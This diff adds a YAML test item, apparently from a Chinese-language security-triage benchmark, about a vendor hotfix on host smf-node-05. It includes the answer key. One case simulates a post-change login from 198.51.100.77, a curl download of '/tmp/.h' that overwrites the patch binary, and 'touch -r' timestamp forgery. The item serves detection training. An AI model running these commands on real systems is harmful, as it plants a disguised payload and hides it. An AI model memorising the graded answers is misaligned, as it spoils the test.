@@ -1,0 +1,50 @@
+title: 厂商补丁
+asks: 有变更单不等于没问题，要核对单子上的文件和机器上的文件是不是同一个
+attack: [T1036.005, T1543.002, T1078]
+split: dev
+host: smf-node-05
+clock: 2026-11-18 14:10
+target: {path: /usr/local/sbin/smf-hotfix, type: elf}
+common:
+  - {at: -5m, login: vendor-eng, from: 10.20.4.5, how: 公钥, result: success}
+  - {at: 0s, run: 'sudo -i', as: vendor-eng, euid: root, id: shell}
+  - {at: 30s, run: 'install -m 755 /home/vendor-eng/smf-hotfix /usr/local/sbin/smf-hotfix', as: root, id: inst, by: shell}
+  - {at: 30s, file: /usr/local/sbin/smf-hotfix, did: create, by: inst, sha: release}
+  - {at: 60s, service: smf-hotfix.service, did: define, runs: /usr/local/sbin/smf-hotfix --self-check}
+  - {at: 62s, service: smf-hotfix.service, did: enable}
+  - {at: 63s, service: smf-hotfix.service, did: start}
+  - {at: 63s, run: '/usr/local/sbin/smf-hotfix --self-check', as: root, id: fix}
+  - {at: 64s, run: '/opt/smf/bin/smfctl status --json', as: root, by: fix}
+  - at: -1d
+    record: 变更单 CHG-88213
+    says: 'SMF 3.1.7 补丁，2026-11-18 14:00-16:00，执行人 vendor-eng。交付文件 smf-hotfix，sha256=<<sha:release>>。安装为开机自检服务。'
+cases:
+  a:
+    title: 变更结束后文件被换掉
+    answer: [malicious, suspicious]
+    why: 变更单上的文件确实装过，但五小时后同一账号从外部地址用密码登录，下载另一个文件覆盖了它，还改回修改时间。现在这个文件不是单子上的那个。
+    trap: 变更单、账号、路径、服务名全都对得上，只有哈希和时间对不上。
+    key:
+      - {fact: 变更之后从外部地址登录, text: ['198.51.100.77']}
+      - {fact: 下载的文件覆盖了补丁程序, text: ['/tmp/.h']}
+      - {fact: 把修改时间改成别的文件的时间, text: ['touch -r']}
+    facts:
+      - {at: 5h, login: vendor-eng, from: 198.51.100.77, how: 密码, result: success}
+      - {at: 301m, run: 'sudo -i', as: vendor-eng, euid: root, id: shell2}
+      - {at: 302m, run: 'curl -s -o /tmp/.h http://198.51.100.77:8000/h', as: root, id: get, by: shell2}
+      - {at: 302m, file: /tmp/.h, did: create, by: get, sha: target}
+      - {at: 303m, run: 'cp /tmp/.h /usr/local/sbin/smf-hotfix', as: root, id: cp, by: shell2}
+      - {at: 303m, file: /usr/local/sbin/smf-hotfix, did: write, by: cp, sha: target}
+      - {at: 304m, run: 'touch -r /opt/smf/bin/smfctl /usr/local/sbin/smf-hotfix', as: root, by: shell2}
+      - {at: 305m, run: 'systemctl restart smf-hotfix', as: root, by: shell2}
+      - {at: 305m, service: smf-hotfix.service, did: start}
+      - {at: 305m, run: '/usr/local/sbin/smf-hotfix --self-check', as: root}
+  b:
+    title: 文件和变更单一致，只做自检
+    answer: benign
+    why: 时间、执行人、文件哈希都和变更单一致，安装后只调用了网元自带的状态命令。
+    trap: 系统目录写入、开机自启同时出现，容易被当成驻留。
+    target: {sha: release}
+    key:
+      - {fact: 变更单登记了同一个文件, text: ['CHG-88213']}
+      - {fact: 运行后只查询了网元状态, text: ['smfctl']}
